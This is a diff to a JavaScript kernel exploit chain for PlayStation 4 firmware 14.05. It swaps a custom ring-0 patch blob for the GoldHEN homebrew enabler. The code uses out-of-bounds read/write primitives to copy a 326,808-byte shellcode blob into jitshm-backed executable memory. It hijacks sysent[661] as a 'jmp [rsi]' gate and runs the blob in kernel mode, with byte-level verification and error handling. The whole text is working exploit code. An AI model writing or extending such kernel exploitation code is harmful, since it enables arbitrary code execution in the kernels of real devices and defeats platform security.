@@ -25,7 +25,7 @@ import {
   HEN_SC_STOCK_FIELDS_PLACEHOLDER,
   HEN_SC_STOCK_SYSCALL_PLACEHOLDER,
   HEN_SC_HENBASE_PLACEHOLDER
-} from "./hen1405_sc.js?v=sc2";
+} from "./hen1405_sc.js?v=sc3";
 
 let aioProbeState = null;
 let umaState = null;
@@ -151,27 +151,25 @@ const GATE_SYSENT_SITES = [
   [0x1102dac, "04000000", "01000000"]
 ];
 
-/* 14.05 HEN ring-0 patch blob (experimental-hen/hen1405_sc.js), generated
-   from the 25 TEXT_SITES in fw14_patch_kexec_1405.js by
-   tools/gen_hen1405_shellcode.py.
-
-   This follows ufm42/wobkot src/ps4/impl.js post_jailbreak():
-     - temporarily arm sysent[661] with sy_args=2 and sy_call = ff26
-       (`jmp qword ptr [rsi]`), whose argument 0 is the executable room;
-     - create a jitshm mapping and mmap it at 0x9_20100000 (MAP_SHARED|
-       MAP_FIXED), then copy the blob there;
-     - invoke the libkernel syscall-661 kexec stub with that room address;
-     - the blob writes the 25 text sites + sysent[11] (the permanent HEN
-       kexec gate), restores sysent[661] to its stock fields and returns;
-     - the route path then loads HEN 14.05 through the H4 loader.
-
-   Byte layout:
-     0x000: blob (3104 bytes), stock checks + HEN writes + sysent[661] restore
-     0xbfc: embedded stock sysent[661] fields, sy_call, and caller henBase
-     0x1000: completion sigil (0x600d600d success / 0x0badf00d fail)
-   The room is mapped with jitshm_create + mmap (wobkot's KEXEC_MAP), with
-   an anonymous fallback only if jitshm is unavailable. */
-const HEN_SC_ROOM_SIZE = 0x4000;
+/* GoldHEN v2.4b19.3 ring-0 blob (fuzz/hen1405_sc.js).
+ *
+ * Flat x86_64 shellcode, 326808 bytes.  Self-contained: entry at offset
+ * 0x16ab grabs the kernel return address from the stack, resolves kbase
+ * internally, detects the firmware (14.05 supported), applies all patches,
+ * and spawns the GoldHEN userland daemon.
+ *
+ * Integration follows the wobkot pattern:
+ *   - temporarily arm sysent[661] with sy_args=2 and sy_call = ff26
+ *     (`jmp qword ptr [rsi]`), argument 0 = executable room;
+ *   - jitshm_create + mmap at 0x9_20100000 (MAP_SHARED|MAP_FIXED);
+ *   - copy the GoldHEN blob into the room;
+ *   - invoke via libkernel syscall-661 kexec stub;
+ *   - GoldHEN runs in ring 0, returns 0 on success via EAX;
+ *   - no placeholder patching - GoldHEN resolves everything itself.
+ *
+ * Room must be >= 0x4FC98 (326808).  Using 0x60000 for alignment margin. */
+const HEN_SC_ROOM_SIZE = 0x60000;
+/* Legacy sigil constants - unused by GoldHEN (kept for reference). */
 const HEN_SC_SIGIL_OFF = 0x1000;
 const HEN_SC_SIGIL = 0x600d600d;
 const HEN_SC_SIGIL_FAIL = 0x0badf00d;
@@ -3637,12 +3635,12 @@ const HEN_KEXEC_MAP_HI = 9;
     return sites;
   };
 
-  /* Map an executable room (jitshm first, anonymous fallback), place the
-     direct syscall-11 gate and the 14.05 HEN shellcode, invoke the gate, and
-     return the completion sigil.  This follows wobkot's post_jailbreak
-     pattern: jitshm-backed executable memory + a syscall gate whose
-     jmp qword ptr [rsi] lands on the shellcode; the shellcode applies all
-     25 text sites and sysent[11] in ring 0 instead of dozens of ROP chains. */
+  /* Map an executable room (jitshm first, anonymous fallback), copy the
+     GoldHEN v2.4b19.3 ring-0 blob there, invoke it through the temporary
+     sysent[661] kexec gate, and return the blob's EAX result.  This follows
+     wobkot's post_jailbreak pattern: jitshm-backed executable memory + a
+     syscall gate whose jmp qword ptr [rsi] lands on the blob; GoldHEN then
+     applies its kernel patches and spawns its userland daemon itself. */
   const runHenShellcode = function (henBase, stock661) {
     if (!henBase || !stock661)
       throw new Error("missing henBase/stock661 state");
@@ -3724,51 +3722,43 @@ const HEN_KEXEC_MAP_HI = 9;
         how = "anon-rw+mprotect";
       }
     }
-    const sigAt = room.add32(HEN_SC_SIGIL_OFF);
-    const sigBytes = u64Bytes(sigAt);
-    const replaceAll = function (pat, rep, want, name) {
-      let count = 0;
-      for (let i = 0; i + pat.length <= scBytes.length; ) {
-        let match = true;
-        for (let j = 0; j < pat.length; j++) {
-          if (scBytes[i + j] !== pat[j]) { match = false; break; }
-        }
-        if (match) {
-          for (let j = 0; j < rep.length; j++) scBytes[i + j] = rep[j];
-          count++;
-          i += pat.length;
-        } else {
-          i++;
-        }
-      }
-      if (count !== want)
-        throw new Error(name + " placeholders " + count + "/" + want);
-    };
-    /* Both success and failure paths write the same sigil address. */
-    replaceAll(hexBytes(HEN_SC_SIGIL_PLACEHOLDER), sigBytes, 2, "sigil");
-    /* Embedded stock sysent[661] fields and caller henBase for the blob's
-       own restore path. */
-    replaceAll(hexBytes(HEN_SC_STOCK_FIELDS_PLACEHOLDER),
-      u64Bytes({ low: stock661.narg >>> 0, hi: stock661.thrcnt >>> 0 }),
-      1, "stock-fields");
-    replaceAll(hexBytes(HEN_SC_STOCK_SYSCALL_PLACEHOLDER),
-      u64Bytes(stock661.call), 1, "stock-syscall");
-    replaceAll(hexBytes(HEN_SC_HENBASE_PLACEHOLDER),
-      u64Bytes(henBase), 1, "henbase");
-    for (let i = 0; i < scBytes.length; i++)
+    /* GoldHEN is self-contained - no placeholder patching.  It grabs the
+       kernel return address from the stack at entry, resolves kbase, detects
+       the firmware, and applies all patches + daemon spawn internally.
+
+       Bulk copy: write8 for 8-byte aligned chunks, write4/write1 for the
+       tail.  This is ~8x faster than the old byte-by-byte write1 loop
+       (326808 write1 calls -> ~40851 write8 + a few tail writes). */
+    const aligned8 = (scBytes.length >>> 3) << 3;
+    for (let i = 0; i < aligned8; i += 8) {
+      const lo = (scBytes[i]        | (scBytes[i + 1] << 8) |
+                  (scBytes[i + 2] << 16) | (scBytes[i + 3] << 24)) >>> 0;
+      const hi = (scBytes[i + 4]    | (scBytes[i + 5] << 8) |
+                  (scBytes[i + 6] << 16) | (scBytes[i + 7] << 24)) >>> 0;
+      p.write8(room.add32(i), { low: lo, hi: hi });
+    }
+    for (let i = aligned8; i < scBytes.length; i++)
       p.write1(room.add32(i), scBytes[i] & 0xff);
-    p.write4(sigAt, 0);
+    /* Verify first 4 bytes landed correctly. */
     const h0 = p.read4(room) >>> 0;
     const wantH0 = ((scBytes[0] | (scBytes[1] << 8) |
                      (scBytes[2] << 16) | (scBytes[3] << 24)) >>> 0);
     if (h0 !== wantH0)
       throw new Error("blob copy mismatch " + hex(h0) + "/" + hex(wantH0));
-    report("OOB HEN SHELLCODE map via=wobkot how=" + how +
+    /* Spot-check the JMP target area (entry trampoline at +0x16ab). */
+    const h16ab = p.read4(room.add32(0x16ab)) >>> 0;
+    const want16ab = ((scBytes[0x16ab] | (scBytes[0x16ab + 1] << 8) |
+                       (scBytes[0x16ab + 2] << 16) | (scBytes[0x16ab + 3] << 24)) >>> 0);
+    if (h16ab !== want16ab)
+      throw new Error("blob verify @0x16ab mismatch " + hex(h16ab) + "/" + hex(want16ab));
+    report("OOB GOLDHEN BLOB map via=wobkot how=" + how +
       " room=" + hex(room) + " size=0x" + size.toString(16) +
-      " blob=" + scBytes.length);
-    /* wobkot calls fn.kexec.invoke(mapping_addr): NativeFunction(0x295) ->
-       libkernel_web syscall-661 stub at 0x2cb40.  sysent[661] is currently
-       the temporary ff26 jmp [rsi] gate, and argument 0 is this room. */
+      " blob=" + scBytes.length + " write8=" + (aligned8 >>> 3) +
+      " tail=" + (scBytes.length - aligned8));
+    /* Invoke via the temporary sysent[661] kexec gate.
+       wobkot: fn.kexec.invoke(mapping_addr) -> NativeFunction(0x295) ->
+       libkernel_web syscall-661 stub at 0x2cb40.  Argument 0 = room.
+       GoldHEN returns 0 on success. */
     let kret = null;
     try {
       const kr = env.callAddr(A(HEN_KEXEC_STUB_RVA), [room]);
@@ -3777,11 +3767,9 @@ const HEN_KEXEC_MAP_HI = 9;
       throw new Error("kexec call: " + String(ke && ke.message ? ke.message : ke) +
         " (temporary sysent[661] may still be armed; cold boot required)");
     }
-    const sigil = p.read4(sigAt) >>> 0;
-    report("OOB HEN KEXEC stub=0x" + HEN_KEXEC_STUB_RVA.toString(16) +
-      " arg=" + hex(room) + " ret=" + String(kret) +
-      " sigil=0x" + sigil.toString(16));
-    return { room: room, sigil: sigil, how: how, ret: null, kret: kret };
+    report("OOB GOLDHEN KEXEC stub=0x" + HEN_KEXEC_STUB_RVA.toString(16) +
+      " arg=" + hex(room) + " kret=" + String(kret));
+    return { room: room, how: how, kret: kret };
   };
 
   /* td->td_proc (+8), then proc->p_fd (+0x48). */
@@ -4691,22 +4679,18 @@ const HEN_KEXEC_MAP_HI = 9;
         " warn=sysent661-temporary-gate-armed-cold-boot-required");
     } else {
       try {
-        report("OOB HEN SHELLCODE start via=wobkot sites=25 sysent=11 tempGate=661");
+        report("OOB GOLDHEN start via=wobkot blob=goldhen-v2.4b19.3 tempGate=661");
         const r = runHenShellcode(henHenBase, henStock661);
-        if (r.sigil === HEN_SC_SIGIL_FAIL)
-          throw new Error("blob failed (sigil=0x0badf00d); sysent[661] " +
-            "restore was attempted by the failure path; cold boot if unsure");
-        if (r.sigil !== HEN_SC_SIGIL)
-          throw new Error("sigil=0x" + r.sigil.toString(16) +
+        if (r.kret !== 0)
+          throw new Error("GoldHEN kexec returned " + String(r.kret) +
             "; sysent[661] may still be armed; cold boot required");
         henRan = true;
         henPatchOk = 1;
         henWpRestored = 1;
         henVerifyText =
-          "sc-sites=25 sc-sysent=11 sc-tempgate=sysent661 sc-gate-restored=1 " +
-          "sc-selfcheck=1 sc-sigil=1";
-        report("OOB HEN SHELLCODE ok=1 how=" + r.how +
-          " room=" + hex(r.room) + " sigil=1 gate=sysent661-restored");
+          "goldhen=v2.4b19.3 kret=0 tempgate=sysent661 self-resolving=1";
+        report("OOB GOLDHEN ok=1 how=" + r.how +
+          " room=" + hex(r.room) + " kret=0");
       } catch (e) {
         henSkip = "shellcode:" + String(e && e.message ? e.message : e);
         report("OOB HEN SHELLCODE FAIL " + henSkip);
